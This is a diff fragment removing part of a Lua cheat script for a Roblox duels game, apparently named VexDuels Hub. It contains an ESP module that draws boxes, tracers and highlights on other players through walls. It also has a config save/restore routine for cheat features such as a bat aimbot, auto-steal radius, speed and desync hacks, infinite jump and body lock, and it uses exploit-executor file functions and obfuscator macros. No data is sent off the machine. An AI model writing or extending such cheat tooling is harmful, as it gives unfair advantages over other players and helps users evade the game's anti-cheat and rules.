-        local function refreshESPColor(newColor)
-            _G._AdaptESPColor = newColor
-            for _, d in pairs(espData) do
-                if d.box then
-                    local st = d.box:FindFirstChildOfClass("UIStroke")
-                    if st then st.Color = newColor end
-                    d.box.BackgroundColor3 = newColor
-                end
-                if d.tracer then d.tracer.BackgroundColor3 = newColor end
-                if d.offscreen then d.offscreen.TextColor3 = newColor end
-                if d.hl then d.hl.FillColor = newColor; d.hl.OutlineColor = newColor end
-            end
-        end
-        _G._AdaptRefreshESPColor = refreshESPColor
-
-        local function createForPlayer(player)
-            if player == LP then return end
-            if espData[player] then return end
-            local box, tracer, offscreen = buildVisuals(player)
-            local d = {box=box, tracer=tracer, offscreen=offscreen, hl=nil}
-            espData[player] = d
-            if player.Character then d.hl = attachHL(player, player.Character) end
-            d.charConn = player.CharacterAdded:Connect(function(char)
-                task.wait(0.4)
-                d.hl = attachHL(player, char)
-            end)
-        end
-        local function clearPlayer(player)
-            local d = espData[player]; if not d then return end
-            if d.charConn then pcall(function() d.charConn:Disconnect() end) end
-            for _, key in ipairs({"box", "tracer", "offscreen", "hl"}) do
-                if d[key] then pcall(function() d[key]:Destroy() end) end
-            end
-            espData[player] = nil
-        end
-
-        hubConnect(Players.PlayerAdded, createForPlayer)
-        hubConnect(Players.PlayerRemoving, clearPlayer)
-
-        task.spawn(function()
-            while espSG.Parent do
-                task.wait(2)
-                for _, p in ipairs(Players:GetPlayers()) do
-                    if p ~= LP then
-                        if not espData[p] then
-                            pcall(createForPlayer, p)
-                        else
-                            local d = espData[p]
-                            local char = p.Character
-                            if char and (not d.hl or d.hl.Parent ~= char) then
-                                pcall(function() if d.hl then d.hl:Destroy() end end)
-                                d.hl = attachHL(p, char)
-                            end
-                        end
-                    end
-                end
-            end
-        end)
-
-        hubConnect(RunService.RenderStepped, LPH_NO_VIRTUALIZE(function()
-            local cam = workspace.CurrentCamera; if not cam then return end
-            local boxOn    = _G._AdaptESPShowBox == true
-            local tracerOn = _G._AdaptESPShowTracer == true
-            local on = boxOn or tracerOn
-            local viewSize = cam.ViewportSize
-            local startX, startY
-            local myChar = LP.Character
-            local myHRP = myChar and myChar:FindFirstChild("HumanoidRootPart")
-            if myHRP then
-                local myScr = cam:WorldToViewportPoint(myHRP.Position + Vector3.new(0, -0.5, 0))
-                if myScr.Z > 0 then
-                    startX = math.clamp(myScr.X, 10, viewSize.X - 10)
-                    startY = math.clamp(myScr.Y, 10, viewSize.Y - 10)
-                end
-            end
-            if not startX then startX = viewSize.X / 2; startY = viewSize.Y * 0.85 end
-
-            for player, d in pairs(espData) do
-                local char = player.Character
-                local hrp = char and char:FindFirstChild("HumanoidRootPart")
-                local hum = char and char:FindFirstChildOfClass("Humanoid")
-                if not on or not hrp or not hum or hum.Health <= 0 then
-                    d.box.Visible = false; d.tracer.Visible = false
-                    d.offscreen.Visible = false
-                else
-                    local topS = cam:WorldToViewportPoint(hrp.Position + Vector3.new(0, 3.2, 0))
-                    local botS = cam:WorldToViewportPoint(hrp.Position + Vector3.new(0, -3.0, 0))
-                    if topS.Z > 0 then
-                        local boxH = math.abs(botS.Y - topS.Y)
-                        local boxW = boxH * 0.55
-                        local cx = (topS.X + botS.X) / 2
-                        local cy = (topS.Y + botS.Y) / 2
-                        d.box.Position = UDim2.new(0, cx - boxW/2, 0, cy - boxH/2)
-                        d.box.Size = UDim2.new(0, boxW, 0, boxH)
-                        d.box.Visible = boxOn
-                        local dx, dy = cx - startX, cy - startY
-                        local length = math.sqrt(dx*dx + dy*dy)
-                        d.tracer.Position = UDim2.new(0, (startX+cx)/2, 0, (startY+cy)/2)
-                        d.tracer.Size = UDim2.new(0, length, 0, 1)
-                        d.tracer.Rotation = math.deg(math.atan2(dy, dx))
-                        d.tracer.Visible = tracerOn
-                        d.offscreen.Visible = false
-                    else
-                        d.box.Visible = false
-                        local rootS = cam:WorldToViewportPoint(hrp.Position)
-                        local centerX, centerY = viewSize.X * 0.5, viewSize.Y * 0.5
-                        local targetX, targetY = rootS.X, rootS.Y
-                        if rootS.Z <= 0 then
-                            targetX = viewSize.X - targetX
-                            targetY = viewSize.Y - targetY
-                        end
-                        local dx, dy = targetX - centerX, targetY - centerY
-                        if math.abs(dx) < 0.001 and math.abs(dy) < 0.001 then dy = -1 end
-                        local margin = 30
-                        local tx = (centerX - margin) / math.max(math.abs(dx), 0.001)
-                        local ty = (centerY - margin) / math.max(math.abs(dy), 0.001)
-                        local edgeScale = math.min(tx, ty)
-                        local edgeX = centerX + dx * edgeScale
-                        local edgeY = centerY + dy * edgeScale
-                        local lineDx, lineDy = edgeX - startX, edgeY - startY
-                        local length = math.sqrt(lineDx * lineDx + lineDy * lineDy)
-                        d.tracer.Position = UDim2.fromOffset((startX + edgeX) * 0.5, (startY + edgeY) * 0.5)
-                        d.tracer.Size = UDim2.fromOffset(length, 1)
-                        d.tracer.Rotation = math.deg(math.atan2(lineDy, lineDx))
-                        d.tracer.Visible = _G._AdaptESPShowTracer == true
-                        d.offscreen.Position = UDim2.fromOffset(edgeX, edgeY)
-                        d.offscreen.Rotation = math.deg(math.atan2(dy, dx)) + 90
-                        d.offscreen.Visible = false
-                    end
-                end
-            end
-        end))
-
-        _G._AdaptESPSetEnabled = function(on)
-            _G._AdaptESPEnabled = on and true or false
-            for _, p in ipairs(Players:GetPlayers()) do
-                if p ~= LP and not espData[p] then pcall(createForPlayer, p) end
-            end
-            for _, d in pairs(espData) do
-                if d.hl then d.hl.Enabled = _G._AdaptESPEnabled end
-            end
-        end
-        _G._AdaptESPSetShowTracer = function(on) _G._AdaptESPShowTracer = on and true or false end
-        _G._AdaptESPSetShowBox    = function(on) _G._AdaptESPShowBox    = on and true or false end
-
-        for _, p in ipairs(Players:GetPlayers()) do
-            if p ~= LP then pcall(createForPlayer, p) end
-        end
-        _G._AdaptESPSetEnabled(_G._VynxAuraESP == true)
-    end
-
-    enableOptimizer  = function() Util.antilag = true;  Enabled.Optimizer = true;  pcall(_G._AdaptStartAntiLag)   end
-    disableOptimizer = function() Util.antilag = false; Enabled.Optimizer = false; pcall(_G._AdaptStopAntiLag)    end
-    enableUltraMode  = function() Util.potato = true;  ultraModeEnabled = true;  pcall(_G._AdaptStartVisualStrip) end
-    disableUltraMode = function() Util.potato = false; ultraModeEnabled = false; pcall(_G._AdaptStopVisualStrip)  end
-    startRemoveAccessories = function() Enabled.ShinyGraphics = true;  Enabled.RemoveAccessories = true;  pcall(startShiny) end
-    stopRemoveAccessories  = function() Enabled.ShinyGraphics = false; Enabled.RemoveAccessories = false; pcall(stopShiny)  end
-
-    _G._AdaptSetNoCamCollision = setNoCamCollision
-    _G._AdaptSetAuraESP  = function(on) pcall(_G._AdaptESPSetEnabled, on) end
-    _G._AdaptSetHeadless = function(on)
-        _G._VynxHeadless = on and true or false
-        pcall(setHeadless, LP.Character, _G._VynxHeadless)
-    end
-    _G._AdaptSetKorblox  = function(m) pcall(_G._RaVeApplyKorblox, m or "Off") end
-    _G._AdaptSetAntiLag  = function(on) if on then enableOptimizer() else disableOptimizer() end end
-    _G._AdaptSetPotato   = function(on) if on then enableUltraMode() else disableUltraMode() end end
-    _G._AdaptSetShiny    = function(on) if on then startRemoveAccessories() else stopRemoveAccessories() end end
-    _G._AdaptSetDarkMode = function(on) pcall(_G._RaVeSetDarkMode, on) end
-
-    do
-        local lastESP, lastBox, lastTrk = nil, nil, nil
-        local lastHeadless, lastKorblox = nil, nil
-        local lastDark, lastDarkLevel = nil, nil
-        local acc = 0
-        hubConnect(RunService.Heartbeat, LPH_NO_VIRTUALIZE(function(dt)
-            acc = acc + dt
-            if acc < 0.2 then return end
-            acc = 0
-
-            local esp = _G._VynxAuraESP == true
-            if esp ~= lastESP then lastESP = esp; pcall(_G._AdaptESPSetEnabled, esp) end
-
-            local box = _G._VynxBoxedESP == true
-            if box ~= lastBox then lastBox = box; _G._AdaptESPShowBox = box end
-
-            local trk = _G._VynxShowTracker == true
-            if trk ~= lastTrk then lastTrk = trk; _G._AdaptESPShowTracer = trk end
-
-            local hl = _G._VynxHeadless == true
-            if hl ~= lastHeadless then
-                lastHeadless = hl
-                pcall(setHeadless, LP.Character, hl)
-            end
-
-            local kb = _G._VynxKorblox or "Off"
-            if kb ~= lastKorblox then lastKorblox = kb; pcall(_G._RaVeApplyKorblox, kb) end
-
-            local dark = _G._VynxDarkModeOn == true
-            if dark ~= lastDark then lastDark = dark; pcall(_G._RaVeSetDarkMode, dark) end
-
-            local lvl = tonumber(_G._VynxDarkness) or 2
-            if lvl ~= lastDarkLevel then lastDarkLevel = lvl; pcall(_G._RaVeSetDarkLevel, lvl) end
-        end))
-    end
-
-    hubConnect(LP.CharacterAdded, function(char)
-        task.wait(0.3)
-        if _G._VynxHeadless then pcall(setHeadless, char, true) end
-        for _ = 1, 10 do
-            task.wait(0.5)
-            if char.Parent == nil then return end
-            local mode = _G._RaVeKorbloxMode
-            if mode == "Off" then return end
-            local needLeft  = (mode == "Left"  or mode == "Both") and char:FindFirstChild("Korblox_LeftLeg")  == nil
-            local needRight = (mode == "Right" or mode == "Both") and char:FindFirstChild("Korblox_RightLeg") == nil
-            if needLeft or needRight then pcall(_G._RaVeApplyKorblox, mode) end
-        end
-    end)
-
-    _G._VexDuelsVisualRuntime = {
-        Destroy = function()
-            pcall(_G._AdaptStopAntiLag)
-            pcall(_G._AdaptStopVisualStrip)
-            pcall(stopShiny)
-            pcall(_G._RaVeSetDarkMode, false)
-            pcall(stopFov); pcall(stopStretch)
-            for _, c in ipairs(_conns) do pcall(function() c:Disconnect() end) end
-            _conns = {}
-            _G._VexDuelsVisualRuntime = nil
-        end,
-    }
-
-    if Enabled.Optimizer then enableOptimizer() end
-    if _G._VezyDisplayMode == "FOV" then startFov()
-    elseif _G._VezyDisplayMode == "STRETCH" then startStretch() end
-    if noCamCollisionEnabled then setNoCamCollision(true) end
-end)()
-
-;(function()
-
-    local LP = LocalPlayer
-    local CFG_FOLDER = "VexDuelsCFG"
-    local SAVE_FILE  = CFG_FOLDER .. "/VexDuelsHub_Auto.json"
-    local OLD_FILE   = "VexDuelsHub_Auto.json"   -- pre-folder location, read once for migration
-    local function ensureFolder()
-        pcall(function()
-            if makefolder and isfolder and not isfolder(CFG_FOLDER) then makefolder(CFG_FOLDER) end
-        end)
-    end
-    ensureFolder()
-    _G._VexDuelsCfgFolder = CFG_FOLDER
-
-    if _G._VexDuelsAutoSaveRuntime and _G._VexDuelsAutoSaveRuntime.Destroy then
-        pcall(_G._VexDuelsAutoSaveRuntime.Destroy)
-    end
-
-    local _conns = {}
-    local function hubConnect(signal, handler)
-        local c = signal:Connect(handler)
-        _conns[#_conns + 1] = c
-        return c
-    end
-
-    local canWrite = (writefile ~= nil)
-    local canRead  = (readfile ~= nil and isfile ~= nil)
-
-    local GLOBAL_KEYS = {
-        "_VynxSpeedMethod", "NormalSpeed_Normal", "NormalSpeed_Carry",
-        "LaggerSpeed_Normal", "LaggerSpeed_Carry", "DesyncSpeed_Normal", "DesyncSpeed_Carry",
-        "_VynxAutoSpeedOn", "_VynxAutoSpeedMode", "_VynxAutoSpeedRange",
-        "_VexDuelsFakeSpeed",
-        "_VynxAutoStealMode", "_VynxAutoGrabPause", "_VynxRagdollSteal", "_AdaptStealBarScale",
-        "_VynxStealRadiusNormal", "_VynxStealRadiusSemi",
-        "_VezyBatAimbotSpeed", "_VezyBatAimbotSpeedLagger", "_VezyBatAimbotSpeedCustom",
-        "_VezyBatAimbotMode", "_VezyBatAimbotOn", "_VezyAutoSwingEnabled",
-        "_VexDuelsAimbotAutoSwing",
-        "_VezyBatCounterOn",
-        "_VynxMirrorTPDown", "_VynxRemoveCamShake",
-        "_VezyBypassChaseSpeed",
-        "_VezyJumpMode", "_AdaptInfJumpMode", "_VynxRagdollMode",
-        "_VynxDropType", "_VynxTPDownMode",
-        "_VynxAutoTPDownEnabled", "_VynxAutoTPDownHeightTrigger",
-        "_VynxAnimPack", "_AdaptAnimPack",
-        "_VexDuelsIntroSong", "_VexDuelsSkipIntro",
-        "_VynxAntiDie", "_VynxAntiFling", "_VynxSafeMode", "_VynxKickWarning",
-        "_AdaptAutoPlayMode", "_KawatanPathMode",
-        "_VezyDisplayMode", "_VezyCustomFOV", "_VezyStretchFOV", "_VynxStretchValue",
-        "_VezyCustomSkyMode", "_VynxAuraESP", "_VynxBoxedESP", "_VynxShowTracker",
-        "_VynxHeadless", "_VynxKorblox", "_VynxDarkModeOn", "_VynxDarkness",
-        "_VynxCustomSkin", "_KawatanSkinColor", "_VlonEBodyType",
-        "_VynxAvatarESP", "_VynxRagdollCountdown",
-        "_VynxESPSelection", "_VynxESPOn",
-        "_VynxBodyLockOn", "_VynxBodyLockRange",
-        "_VynxMobileBtnScale", "_VynxMobileCircle", "_VezyHideSideBtns",
-        "_VexDuelsUIScale", "_VexDuelsUIWidth", "_VexDuelsUIHeight", "_VynxUILocked",
-        "_VexDuelsBgEffect", "_VexDuelsThemeName", "_VexDuelsAccent1Name", "_VexDuelsAccent2Name",
-        "_VezyBgOpacity", "_VezyBtnOpacity", "_VezyBgImageId",
-        "_VynxInstaResetKey",
-    }
-
-    local function isScalar(v)
-        local t = type(v)
-        return t == "string" or t == "number" or t == "boolean"
-    end
-
-    local function collect()
-        local cfg = { version = 1 }
-
-        cfg.globals = {}
-        for _, key in ipairs(GLOBAL_KEYS) do
-            local v = _G[key]
-            if isScalar(v) then cfg.globals[key] = v end
-        end
-
-        cfg.keybinds = {}
-        pcall(function()
-            for name, kc in pairs(Keybinds) do
-                if typeof(kc) == "EnumItem" then cfg.keybinds[name] = kc.Name end
-            end
-        end)
-
-        cfg.enabled = {}
-        pcall(function()
-            for name, on in pairs(Enabled) do cfg.enabled[name] = on == true end
-        end)
-        cfg.settings = {}
-        pcall(function()
-            cfg.settings.StealRadius = Settings.StealRadius
-            cfg.settings.AutoStealEnabled = Settings.AutoStealEnabled == true
-        end)
-
-        pcall(function()
-            cfg.speed = { family = Spd.family, carry = Spd.carry == true }
-        end)
-
-        cfg.flags = {}
-        pcall(function()
-            cfg.flags.autoBat        = autoBatToggled == true
-            cfg.flags.autoSwing      = autoSwingEnabled == true
-            cfg.flags.medusaCounter  = medusaCounterEnabled == true
-            cfg.flags.batCounter     = (BC and BC.enabled) == true
-            cfg.flags.noCamCollision = noCamCollisionEnabled == true
-            cfg.flags.ultraMode      = ultraModeEnabled == true
-            cfg.flags.desync         = desyncEnabled == true
-        end)
-
-        pcall(function()
-            local c = _G._VexDuelsAccent
-            if typeof(c) == "Color3" then
-                cfg.accent = { math.floor(c.R * 255 + 0.5), math.floor(c.G * 255 + 0.5), math.floor(c.B * 255 + 0.5) }
-            end
-        end)
-
-        cfg.ui = {}
-        pcall(function() cfg.ui.scale = UI_SCALE end)
-        pcall(function()
-            local outer = _G.VynxOuterRef
-            if outer and outer.Parent then
-                local p, s = outer.Position, outer.Size
-                cfg.ui.winPos  = { p.X.Scale, p.X.Offset, p.Y.Scale, p.Y.Offset }
-                cfg.ui.winSize = { s.X.Scale, s.X.Offset, s.Y.Scale, s.Y.Offset }
-                cfg.ui.winVisible = (_G._VexDuelsHubShown and _G._VexDuelsHubShown()) or (outer.Visible == true)
-            end
-        end)
-
-        pcall(function()
-            if type(_G._VlPbPos) == "table" and #_G._VlPbPos == 4 then
-                cfg.stealBarPos = _G._VlPbPos
-            end
-            cfg.stealBarScale = tonumber(_G._AdaptStealBarScale) or 1.0
-        end)
-
-        pcall(function()
-            local frame = _G._VezyMobileButtonsFrame
-            local parent = frame and frame.Parent
-            if parent then
-                local out = {}
-                for _, child in ipairs(parent:GetChildren()) do
-                    if child:IsA("TextButton") and child.Name:sub(1, 3) == "MB_" then
-                        local p = child.Position
-                        out[child.Name:sub(4)] = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
-                    end
-                end
-                if next(out) then
-                    cfg.mobileBtnPos = out
-                    cfg.mobileBtnLayout = _G._VynxMobileLayoutVersion
-                end
-                if type(_G._VynxMobileShown) == "table" then
-                    local hidden = {}
-                    for k, v in pairs(_G._VynxMobileShown) do
-                        if v == false then hidden[k] = false end
-                    end
-                    if next(hidden) then cfg.mobileBtnShown = hidden end
-                end
-                if frame then cfg.ui.mobileVisible = frame.Visible == true end
-            end
-        end)
-
-        pcall(function()
-            if _G._VexDuelsCollectPanels then cfg.panels = _G._VexDuelsCollectPanels() end
-        end)
-
-        -- every UI control value (toggles, sliders, inputs) so nothing visible is lost
-        pcall(function()
-            local ui = {}
-            for key, v in pairs(Vex.config) do
-                if key ~= "shareCode" and isScalar(v) then ui[key] = v end
-            end
-            cfg.vexui = ui
-        end)
-        pcall(function()
-            local p = root.Position
-            cfg.ui = cfg.ui or {}
-            cfg.ui.rootPos = { p.X.Scale, p.X.Offset, p.Y.Scale, p.Y.Offset }
-        end)
-        pcall(function()
-            if type(_G._VezyMobileBtnPos) == "table" then
-                local out = {}
-                for k, v in pairs(_G._VezyMobileBtnPos) do
-                    if type(v) == "table" and #v == 4 then out[k] = { v[1], v[2], v[3], v[4] } end
-                end
-                cfg.mobilePos = out
-            end
-        end)
-
-        return cfg
-    end
-
-    local function apply(cfg)
-        if type(cfg) ~= "table" then return end
-
-        if type(cfg.globals) == "table" then
-            for key, v in pairs(cfg.globals) do
-                if isScalar(v) then _G[key] = v end
-            end
-        end
-
-        if type(cfg.keybinds) == "table" then
-            pcall(function()
-                for name, keyName in pairs(cfg.keybinds) do
-                    if Keybinds[name] ~= nil and type(keyName) == "string" and Enum.KeyCode[keyName] then
-                        Keybinds[name] = Enum.KeyCode[keyName]
-                    end
-                end
-            end)
-        end
-
-        if type(cfg.settings) == "table" then
-            pcall(function()
-                if tonumber(cfg.settings.StealRadius) then
-                    Settings.StealRadius = tonumber(cfg.settings.StealRadius)
-                    Values.STEAL_RADIUS = Settings.StealRadius
-                    if RadiusInput then RadiusInput.Text = tostring(Settings.StealRadius) end
-                end
-                if cfg.settings.AutoStealEnabled ~= nil then
-                    Settings.AutoStealEnabled = cfg.settings.AutoStealEnabled == true
-                end
-            end)
-        end
-
-        if type(cfg.accent) == "table" and #cfg.accent == 3 then
-            pcall(function()
-                local c = Color3.fromRGB(cfg.accent[1], cfg.accent[2], cfg.accent[3])
-                if _G._VexDuelsApplyAccent then _G._VexDuelsApplyAccent(c)
-                elseif _G._VexDuelsSetTagColor then _G._VexDuelsSetTagColor(c) end
-            end)
-        end
-
-        if type(cfg.ui) == "table" then
-            pcall(function()
-                if tonumber(cfg.ui.scale) and _G._VynxApplyUIScale then
-                    _G._VynxApplyUIScale(math.clamp(tonumber(cfg.ui.scale), 0.5, 2.0))
-                end
-            end)
-            pcall(function()
-                local outer = _G.VynxOuterRef
-                if not (outer and outer.Parent) then return end
-                local p, s = cfg.ui.winPos, cfg.ui.winSize
-                if type(p) == "table" and #p == 4 then
-                    outer.Position = UDim2.new(p[1], p[2], p[3], p[4])
-                end
-                if type(s) == "table" and #s == 4 and (s[2] > 0 or s[4] > 0) then
-                    outer.Size = UDim2.new(s[1], s[2], s[3], s[4])
-                end
-            end)
-            pcall(function()
-                if cfg.ui.winVisible ~= nil then
-                    _G._VexDuelsWantMinimized = cfg.ui.winVisible == false
-                    if _G._VexDuelsSetMinimized then _G._VexDuelsSetMinimized(_G._VexDuelsWantMinimized) end
-                end
-            end)
-        end
-
-        pcall(function()
-            if type(cfg.stealBarPos) == "table" and #cfg.stealBarPos == 4 then
-                _G._VlPbPos = cfg.stealBarPos
-                if _G._VynxApplyStealBarPos then _G._VynxApplyStealBarPos() end
-            end
-            local sc = tonumber(cfg.stealBarScale)
-            if sc then
-                _G._AdaptStealBarScale = sc
-                if _G._RaVeSetStealBarScale then _G._RaVeSetStealBarScale(sc * 100 * (_G._VexDuelsDeviceScale or 1)) end
-                if _G._VynxRefreshStealBarScale then pcall(_G._VynxRefreshStealBarScale) end
-            end
-        end)
-
-        pcall(function()
-            if type(cfg.mobileBtnPos) ~= "table" then return end
-            if cfg.mobileBtnLayout ~= _G._VynxMobileLayoutVersion then
-                _G._VezyMobileBtnPos = nil
-                return
-            end
-            _G._VezyMobileBtnPos = cfg.mobileBtnPos
-            local frame = _G._VezyMobileButtonsFrame
-            local parent = frame and frame.Parent
-            if not parent then return end
-            for key, pos in pairs(cfg.mobileBtnPos) do
-                local btn = parent:FindFirstChild("MB_" .. key)
-                if btn and tonumber(pos.xs) then
-                    btn.Position = UDim2.new(pos.xs, pos.xo, pos.ys, pos.yo)
-                end
-            end
-        end)
-        pcall(function()
-            if cfg.ui and cfg.ui.mobileVisible ~= nil and _G._VezyMobileButtonsFrame then
-                _G._VezyMobileButtonsFrame.Visible = cfg.ui.mobileVisible == true
-            end
-            _G._VynxMobileShown = _G._VynxMobileShown or {}
-            if type(cfg.mobileBtnShown) == "table" then
-                for k, v in pairs(cfg.mobileBtnShown) do
-                    if v == false then _G._VynxMobileShown[k] = false end
-                end
-            end
-            if _G._VynxApplyMobileBtnScale and tonumber(_G._VynxMobileBtnScale) then
-                _G._VynxApplyMobileBtnScale(_G._VynxMobileBtnScale)
-            end
-            if VisualSetters.MobileCircle then
-                pcall(VisualSetters.MobileCircle, _G._VynxMobileCircle == true)
-            end
-            if _G._VynxApplyHideMobile then
-                pcall(_G._VynxApplyHideMobile, _G._VezyHideSideBtns == true)
-            end
-            if VisualSetters.HideSideBtns then
-                pcall(VisualSetters.HideSideBtns, _G._VezyHideSideBtns == true)
-            end
-            if VisualSetters.SkipIntro then
-                pcall(VisualSetters.SkipIntro, _G._VexDuelsSkipIntro == true)
-            end
-            if _G._VynxRefreshMobilePickRows then pcall(_G._VynxRefreshMobilePickRows) end
-        end)
-
-        pcall(function()
-            if type(cfg.speed) == "table" then
-                Spd.SetProfile(cfg.speed.family or "normal", cfg.speed.carry == true)
-            end
-        end)
-
-        pcall(function()
-            if type(cfg.mobilePos) == "table" then
-                _G._VezyMobileBtnPos = cfg.mobilePos
-                if _G._VynxRefreshMobileButtons then _G._VynxRefreshMobileButtons() end
-            end
-        end)
-        pcall(function()
-            local rp = cfg.ui and cfg.ui.rootPos
-            if type(rp) == "table" and #rp == 4 then
-                root.Position = UDim2.new(rp[1], rp[2], rp[3], rp[4])
-            end
-        end)
-        pcall(function()
-            if Vex.refreshKeybinds then Vex.refreshKeybinds() end
-        end)
-        pcall(function()
-            if _G._VynxRefreshHdrLockIcon then _G._VynxRefreshHdrLockIcon() end
-            if VisualSetters.LockUI then VisualSetters.LockUI(_G._VynxUILocked == true) end
-        end)
-        pcall(function()
-            applyThemePreset(_G._VexDuelsThemeName or "Default")
-            Vex.applyAccentColors()
-            Vex.setBackgroundEffect(_G._VexDuelsBgEffect or "None")
-            if _G._VynxRefreshBgEffect then _G._VynxRefreshBgEffect() end
-            if _G._VynxRefreshThemePreset then _G._VynxRefreshThemePreset() end
-        end)
-
-        local en = type(cfg.enabled) == "table" and cfg.enabled or {}
-        local fl = type(cfg.flags) == "table" and cfg.flags or {}
-
-        pcall(function()
-            for name, v in pairs(en) do Enabled[name] = v == true end
-        end)
-
-        pcall(function()
-            if en.InfiniteJump then _G.VezyEnableInfJump() end
-            if en.AntiRagdoll then startAntiRagdoll() end
-            if en.AutoSteal then startAutoSteal() end
-            if en.Optimizer then enableOptimizer() end
-            if fl.ultraMode then enableUltraMode() end
-            if en.RemoveAccessories or en.ShinyGraphics then startRemoveAccessories() end
-            if en.Unwalk then startUnwalk() end
-            if fl.noCamCollision then noCamCollisionEnabled = true; enableNoCameraCollision() end
-            if fl.medusaCounter then medusaCounterEnabled = true; setupMedusaCounter(LP.Character) end
-            if fl.batCounter then _G.VezyStartBatCounter() end
-            if _G._VynxBodyLockOn and _G._VexDuelsStartBodyLock then _G._VexDuelsStartBodyLock() end
-            if _G._VexDuelsSetAvatarESP then _G._VexDuelsSetAvatarESP(_G._VynxAvatarESP == true) end
-            if fl.autoSwing then
-                autoSwingEnabled = true
-                _G._VezyAutoSwingEnabled = true
-            end
-            if fl.autoBat then
-                autoBatToggled = true
-                _G._VezyBatAimbotOn = true
-                if _G.VezyStartBatAimbotDispatch then _G.VezyStartBatAimbotDispatch() end
-            end
-        end)
-
-        pcall(function()
-            for name, v in pairs(en) do
-                local setter = VisualSetters[name]
-                if setter then pcall(setter, v == true) end
-            end
-            if VisualSetters.AutoBat then pcall(VisualSetters.AutoBat, fl.autoBat == true) end
-            if VisualSetters.AutoSwing then pcall(VisualSetters.AutoSwing, fl.autoSwing == true) end
-            if VisualSetters.AimbotAutoSwing then pcall(VisualSetters.AimbotAutoSwing, _G._VexDuelsAimbotAutoSwing ~= false) end
-            if VisualSetters.MedusaCounter then pcall(VisualSetters.MedusaCounter, fl.medusaCounter == true) end
-            if VisualSetters.BatCounter then pcall(VisualSetters.BatCounter, fl.batCounter == true) end
-            if VisualSetters.BodyLock then pcall(VisualSetters.BodyLock, _G._VynxBodyLockOn == true) end
-            if VisualSetters.NoCam then pcall(VisualSetters.NoCam, fl.noCamCollision == true) end
-            if VisualSetters.UltraMode then pcall(VisualSetters.UltraMode, fl.ultraMode == true) end
-            if VisualSetters.AntiDie then pcall(VisualSetters.AntiDie, _G._VynxAntiDie == true) end
-            if VisualSetters.AntiFling then pcall(VisualSetters.AntiFling, _G._VynxAntiFling == true) end
-            if VisualSetters.SafeMode then pcall(VisualSetters.SafeMode, _G._VynxSafeMode == true) end
-            if VisualSetters.MirrorTPDown then pcall(VisualSetters.MirrorTPDown, _G._VynxMirrorTPDown == true) end
-            if VisualSetters.RemoveCamShake then pcall(VisualSetters.RemoveCamShake, _G._VynxRemoveCamShake == true) end
-            if VisualSetters.Headless then pcall(VisualSetters.Headless, _G._VynxHeadless == true) end
-            if VisualSetters.DarkMode then pcall(VisualSetters.DarkMode, _G._VynxDarkModeOn == true) end
-            if VisualSetters.AutoSpeed then pcall(VisualSetters.AutoSpeed, _G._VynxAutoSpeedOn == true) end
-            if VisualSetters.RagdollSteal then pcall(VisualSetters.RagdollSteal, _G._VynxRagdollSteal == true) end
-            if VisualSetters.CustomSkin then pcall(VisualSetters.CustomSkin, _G._VynxCustomSkin == true) end
-            if _G._VlonEBodyType and _G._VlonEBodyType ~= "OFF" and _G._VexDuelsSetBodyType then
-                task.spawn(function() pcall(_G._VexDuelsSetBodyType, _G._VlonEBodyType) end)
-            end
-            if _G._VynxCustomSkin == true and _G._VexDuelsSetCustomSkin then
-                task.spawn(function() pcall(_G._VexDuelsSetCustomSkin, true) end)
-            end
-            if VisualSetters.AutoTPDown then pcall(VisualSetters.AutoTPDown, _G._VynxAutoTPDownEnabled == true) end
-        end)
-
-        pcall(function()
-            for name, lbl in pairs(KB) do
-                local kc = Keybinds[name]
-                if lbl and lbl.Parent then
-                    lbl.Text = _G._VexDuelsKeyName(kc)
-                end
-            end
-        end)
-        for _, fn in ipairs({
-            "_VynxRefreshSpeedModes", "_VynxRefreshSpeedMethod", "_VynxRefreshAutoSpeedMode",
-            "_VynxRefreshAutoStealMode", "_VynxRefreshRagdollMode",
-            "_VynxRefreshAimbotModeBtns",
-            "_VezyRefreshJumpModeBtns", "_VynxRefreshDropType", "_VynxRefreshAnimPack",
-            "_VynxRefreshIntroSong",
-            "_VezyRefreshSkyTheme", "_VezyRefreshDisplayMode", "_VynxRefreshDarkness",
-            "_VezyRefreshCustomFOV", "_VezyRefreshStretchFOV",
-            "_VynxRefreshESPKind", "_VynxSyncESPRow", "_VynxRefreshBodyLockRange",
-            "_VynxRefreshCustomSkin", "_VynxRefreshBodyType",
-            "_VynxRefreshHdrLockIcon",
-            "_AdaptRefreshAutoPlayMode",
-            "_VynxRefreshInstaResetKey", "_VynxRefreshDuelLaggerKey", "_VezyRefreshStealBarScale",
-            "_VexDuelsSyncMobileSpeedBtns", "_VynxSyncMobileBtns",
-            "_VynxRefreshSpeedInputs", "_VynxRefreshUISizeButtons",
-            "_VynxRefreshMobileBtnSizeButtons", "_VynxRefreshUIToggleKey",
-            "VezySyncBgPicker", "_VynxRefreshAutoSteal", "_VynxRefreshKorblox",
-            "_VynxRefreshAutoGrabPause",
-            "_VynxRefreshStealRadius",
-        }) do
-            if type(_G[fn]) == "function" then pcall(_G[fn]) end
-        end
-
-        pcall(function()
-            local ui = cfg.vexui
-            if type(ui) == "table" then
-                -- interface toggles: restore the switch AND its real effect
-                if ui.clearModeEnabled ~= nil then
-                    Vex.silent.clearModeEnabled(ui.clearModeEnabled == true)
-                    applyClearMode(ui.clearModeEnabled == true)
-                end
-                if ui.blurEnabled ~= nil then
-                    Vex.silent.blurEnabled(ui.blurEnabled == true)
-                    refreshBlur()
-                end
-                if ui.showStats ~= nil then
-                    Vex.silent.showStats(ui.showStats == true)
-                    statsLabel.Visible = ui.showStats == true
-                end
-            end
-            -- speed-mode switches mirror the saved speed profile
-            local sp = cfg.speed
-            if type(sp) == "table" and Vex.silent then
-                Vex.silent.carryMode(sp.family == "normal" and sp.carry == true)
-                Vex.silent.laggerMode(sp.family == "lagger")
-                Vex.silent.customMode(sp.family == "custom")
-            end
-        end)
-        pcall(function()
-            local function pushInput(key, v) if Vex.inputs and Vex.inputs[key] and v ~= nil then Vex.inputs[key](v) end end
-            local function pushSlider(key, v) if Vex.sliders and Vex.sliders[key] and v ~= nil then Vex.sliders[key](v) end end
-            pushInput("normalSpeed", _G.NormalSpeed_Normal)
-            pushInput("carrySpeed", _G.NormalSpeed_Carry)
-            pushInput("laggerNormal", _G.LaggerSpeed_Normal)
-            pushInput("laggerCarry", _G.LaggerSpeed_Carry)
-            pushInput("desyncNormal", _G.DesyncSpeed_Normal)
-            pushInput("desyncCarry", _G.DesyncSpeed_Carry)
-            pushInput("lockRange", _G._VynxBodyLockRange)
